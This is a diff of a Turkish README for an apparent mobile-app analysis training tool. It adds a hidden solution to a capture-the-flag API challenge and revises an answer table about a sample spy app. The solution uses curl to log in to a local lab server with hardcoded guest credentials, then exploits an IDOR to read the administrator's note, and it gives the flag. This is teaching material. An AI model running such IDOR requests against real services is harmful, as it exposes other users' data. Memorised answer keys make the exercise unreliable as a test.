@@ -24,9 +24,31 @@
 | Soru | Cevap | Rapordaki bölüm |
 |---|---|---|
 | Uygulamanın paket adı nedir? | `com.casus.uygulama` | UYGULAMA |
-| Bilgileri hangi adrese ve porta gönderiyor? | `toplama.example`, port `8443` | UYGULAMANIN YAPTIKLARI |
+| Bilgileri hangi adrese ve porta gönderiyor? | `toplama.example`, port `8443` | API İSTEKLERİ |
 | Hangi token'ı kaydediyor? | `Kd9-anahtar-77` | UYGULAMANIN YAPTIKLARI |
 | Google API anahtarı nedir? | `AIzaSyA1234567890abcdefghijklmnopqrstuv` | ADRESLER VE ANAHTARLAR |
 | SMS'leri okumak için hangi izni istiyor? | `android.permission.READ_SMS` | İZİNLER |
 
-Bu uygulama zararsızdır, adresi gerçek değildir. Örnek için yazıldı.
+## API sorusu
+
+`api_sorusu.apk` flag'i sunucudan alıyor. Önce sunucuyu başlat: `python3 examples/api_sunucu.py`. Sonra `mobillens_sonuc/api_istekleri.txt` dosyasındaki komutları dene.
+
+<details><summary>Çözümü göster</summary>
+
+1. `strings.xml` içinde hazır bir kullanıcı var: `misafir` / `misafir123`. Giriş isteğini at, `token` değerini al:
+
+```bash
+curl -i 'http://127.0.0.1:5000/api/giris' -H 'X-Uygulama-Anahtari: kedi-mobil-2026' -H 'Content-Type: application/json' -d '{"kullanici":"misafir","parola":"misafir123"}'
+```
+
+2. Uygulama yalnızca 7 numaralı notu istiyor. Raporun **Fikir** satırındaki gibi numarayı değiştir. 1 numara yöneticinin notudur:
+
+```bash
+curl -i 'http://127.0.0.1:5000/api/notlar/1' -H 'Authorization: Bearer misafir-7f3a91'
+```
+
+Flag: `STMCTF{api_sorusu}`. Bu açığın adı **IDOR**: sunucu, notun sana ait olup olmadığını kontrol etmiyor.
+
+</details>
+
+`bilgi_sorusu.apk` zararsızdır, adresi gerçek değildir. Örnek için yazıldı.
